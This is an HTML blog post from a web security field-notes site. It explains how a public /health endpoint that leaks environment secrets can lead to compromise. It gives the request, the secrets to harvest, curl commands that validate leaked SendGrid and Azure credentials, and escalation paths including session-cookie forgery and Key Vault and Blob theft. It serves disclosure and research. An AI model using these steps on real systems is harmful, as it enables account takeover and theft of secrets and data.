@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Never More — Can you compromise a multi-billion dollar company via /health?</title>
+<meta name="description" content="A public field notebook of web security research: walkthroughs, bypasses, and hard-won notes on XSS, auth, SSRF, injection, cloud, and the odd browser escape.">
+<link rel="stylesheet" href="../theme.css">
+</head>
+<body class="section-post" id="top">
+<header class="topbar">
+<div class="topbar-inner">
+<a class="brand" href="../index.html"><span class="brand-orb"><img src="../assets/chrome/emblem.jpg" alt=""></span><span class="brand-text"><span class="brand-name">nevermore</span><span class="brand-sub">Security Research / Field Notes</span></span></a>
+<nav class="nav-pills" aria-label="Blog sections"><a class="nav-pill" href="../index.html">Home</a><a class="nav-pill" href="../archive.html">Archive</a><a class="nav-pill" href="../about.html">About</a></nav>
+<div class="top-right"><span class="top-pill">19 posts · 12 topics</span><span class="rank-orb" aria-hidden="true">S</span></div>
+</div>
+</header>
+<aside class="dock" aria-label="Quick navigation"><a class="dock-link" href="../index.html"><b>HM</b><span>HOME</span></a><a class="dock-link" href="../archive.html"><b>AR</b><span>ARCH</span></a><a class="dock-link" href="../about.html"><b>AB</b><span>ABOUT</span></a><span class="dock-line" aria-hidden="true"></span><a class="dock-link" href="#top" aria-label="Back to top"><b>✦</b><span>TOP</span></a></aside>
+<main class="page">
+<header class="page-header"><div class="kicker"><span class="dot-green" aria-hidden="true"></span>DISPATCH // INFO DISCLOSURE</div><h1 class="page-title">Can you compromise a multi-billion dollar company via /health?</h1><p class="page-totals">Dec 27, 2026 · Info Disclosure · 1 min read · <a class="inline-link" href="../index.html">back to home</a></p></header>
+<div class="reading-layout"><aside class="panel-double reading-rail"><div class="panel-kicker">DISPATCH DETAILS</div><dl class="meta-list"><div class="meta-row"><dt>Date</dt><dd>Dec 27, 2026</dd></div><div class="meta-row"><dt>Topic</dt><dd>Info Disclosure</dd></div><div class="meta-row"><dt>Tags</dt><dd>#health, #secrets, #azure, #sendgrid, #session, #info-disclosure</dd></div><div class="meta-row"><dt>Source</dt><dd><a class="inline-link" href="https://hackt.us/can-you-compromise-a-multi-billion-dollar-company-via-health" target="_blank" rel="noopener noreferrer">hackt.us ↗</a></dd></div><div class="meta-row"><dt>Length</dt><dd>89 words · 1 min</dd></div></dl><div class="rail-divider"></div><a class="inline-link" href="../archive.html">back to archive</a></aside><div class="reading-main"><article class="panel-double note-panel post-panel"><div class="hunt-content"><p>Precondition: public <code class="inline-code" dir="ltr">/health</code> endpoint returning serialized application configuration and environment variables.</p>
+<pre dir="ltr"><code>GET /health HTTP/1.1
+Host: target.example.com</code></pre>
+<p>Look in <code class="inline-code" dir="ltr">sys_config</code> / env for: Azure AD client/tenant secret, SendGrid API token, Express <code class="inline-code" dir="ltr">APP_SESSION_KEY</code>, database and blob connection strings, OAuth client IDs.</p>
+<p>Non-destructive checks:</p>
+<pre dir="ltr"><code>curl -X POST https://api.sendgrid.com/v3/mail/send \
+  -H &quot;Authorization: Bearer &lt;SENDGRID_API_KEY&gt;&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;personalizations&quot;:[{&quot;to&quot;:[{&quot;email&quot;:&quot;&lt;recipient&gt;&quot;}]}],&quot;from&quot;:{&quot;email&quot;:&quot;&lt;sender&gt;&quot;},&quot;subject&quot;:&quot;test&quot;,&quot;content&quot;:[{&quot;type&quot;:&quot;text/plain&quot;,&quot;value&quot;:&quot;test&quot;}]}&#x27;</code></pre>
+<pre dir="ltr"><code>curl -X POST https://login.microsoftonline.com/&lt;tenant&gt;.onmicrosoft.com/oauth2/v2.0/token \
+  -d &quot;client_id=&lt;client_id&gt;&quot; -d &quot;client_secret=&lt;client_secret&gt;&quot; \
+  -d &quot;scope=https://graph.microsoft.com/.default&quot; -d &quot;grant_type=client_credentials&quot;</code></pre>
+<p>Escalation paths: forge Express session cookie with leaked <code class="inline-code" dir="ltr">APP_SESSION_KEY</code> via <code class="inline-code" dir="ltr">cookie-signature</code>; use Azure token against Key Vault (<code class="inline-code" dir="ltr">GET https://&lt;vault&gt;.vault.azure.net/secrets?api-version=7.4</code>); list/download Blob storage. Impact: sender spoofing, Azure tenant access, admin session forgery, secret/database theft. Stop at non-destructive proof; report and rotate every leaked secret.</p></div></article><div class="pager"><a class="pager-link" href="tomcat-jmx-accesslogvalve-rce.html"><span>← newer</span><b>From Tomcat JMX Proxy to RCE via AccessLogValve Injection</b></a><a class="pager-link" href="cognito-identity-pool-s3-overwrite.html"><span>older →</span><b>What Can You Do With a Leaked Cognito Identity Pool ID?</b></a></div></div></div>
+</main>
+<footer class="site-footer">
+<div class="footer-inner">
+<div class="panel-double footer-panel">
+<div class="footer-top">
+<span class="footer-note"><span class="dot-green" aria-hidden="true"></span>Built from Markdown · No trackers · Static on GitHub Pages</span>
+<nav class="footer-nav" aria-label="Footer sections"><a class="footer-link" href="../index.html">Home</a><a class="footer-link" href="../archive.html">Archive</a><a class="footer-link" href="../about.html">About</a></nav>
+</div>
+</div>
+</div>
+</footer>
+</body>
+</html>
